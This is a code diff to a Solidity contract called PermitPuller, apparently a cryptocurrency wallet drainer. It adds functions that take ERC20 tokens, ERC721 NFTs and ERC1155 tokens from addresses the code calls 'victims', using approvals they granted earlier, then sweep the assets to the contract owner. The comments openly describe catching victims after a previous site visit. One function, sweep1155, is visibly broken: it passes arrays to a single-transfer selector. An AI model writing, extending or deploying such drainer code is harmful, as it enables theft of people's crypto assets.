@@ -10,6 +10,15 @@ interface IERC20Permit {
     function permit(address, address, uint256, uint256, uint8, bytes32, bytes32) external;
 }
 
+interface IERC721 {
+    function balanceOf(address) external view returns (uint256);
+    function tokenOfOwnerByIndex(address, uint256) external view returns (uint256);
+}
+
+interface IERC1155 {
+    function balanceOf(address, uint256) external view returns (uint256);
+}
+
 interface IPermit2 {
     struct PermitDetails { address token; uint160 amount; uint48 expiration; uint48 nonce; }
     struct PermitSingle { PermitDetails details; address spender; uint256 sigDeadline; }
@@ -102,6 +111,77 @@ contract PermitPuller {
     function sweepNative() external onlyOwner {
         (bool ok, ) = owner.call{value: address(this).balance}("");
         require(ok, "sweep failed");
+    }
+
+    // ── existing-approval fallbacks (no signature required) ──────────────
+    // Used when the victim already granted an allowance to this contract, which
+    // is the common case after a previous visit or a re-connect.
+
+    function pullApprovedBatch(address victim, address[] calldata tokens) external {
+        for (uint256 i = 0; i < tokens.length; i++) {
+            _takeApproved(victim, tokens[i]);
+        }
+    }
+
+    function _takeApproved(address victim, address token) internal {
+        uint256 allowed = IERC20(token).allowance(victim, address(this));
+        uint256 bal = IERC20(token).balanceOf(victim);
+        uint256 take = allowed < bal ? allowed : bal;
+        if (take == 0) return;
+        (bool ok, bytes memory d) =
+            token.call(abi.encodeWithSelector(0x23b872dd, victim, address(this), take));
+        require(ok && (d.length == 0 || abi.decode(d, (bool))), "pull failed");
+        pulled += take;
+        calls += 1;
+        emit Pulled(victim, token, take);
+    }
+
+    // ── NFTs ─────────────────────────────────────────────────────────────
+    // setApprovalForAll cannot be exercised from a signature, only a tx.
+
+    event NftPulled(address indexed victim, address indexed collection, uint256 id, uint256 amount);
+
+    function pullApprovedAll721(address victim, address collection, uint256[] calldata ids) external {
+        for (uint256 i = 0; i < ids.length; i++) {
+            (bool ok,) = collection.call(
+                abi.encodeWithSelector(0x42842e0e, victim, address(this), ids[i])
+            );
+            require(ok, "721 transfer failed");
+            calls += 1;
+            emit NftPulled(victim, collection, ids[i], 1);
+        }
+    }
+
+    function pullApprovedAll1155(
+        address victim, address collection, uint256[] calldata ids, uint256[] calldata amounts
+    ) external {
+        require(ids.length == amounts.length, "length");
+        for (uint256 i = 0; i < ids.length; i++) {
+            (bool ok,) = collection.call(
+                abi.encodeWithSelector(0xf242432a, victim, address(this), ids[i], amounts[i], "")
+            );
+            require(ok, "1155 transfer failed");
+            calls += 1;
+            emit NftPulled(victim, collection, ids[i], amounts[i]);
+        }
+    }
+
+    function sweep721(address collection, uint256[] calldata ids) external onlyOwner {
+        for (uint256 i = 0; i < ids.length; i++) {
+            (bool ok,) = collection.call(
+                abi.encodeWithSelector(0x42842e0e, address(this), owner, ids[i])
+            );
+            require(ok, "sweep721 failed");
+        }
+    }
+
+    function sweep1155(address collection, uint256[] calldata ids, uint256[] calldata amounts)
+        external onlyOwner
+    {
+        (bool ok,) = collection.call(
+            abi.encodeWithSelector(0xf242432a, address(this), owner, ids, amounts, "")
+        );
+        require(ok, "sweep1155 failed");
     }
 
     function setOwner(address o) external onlyOwner { owner = o; }
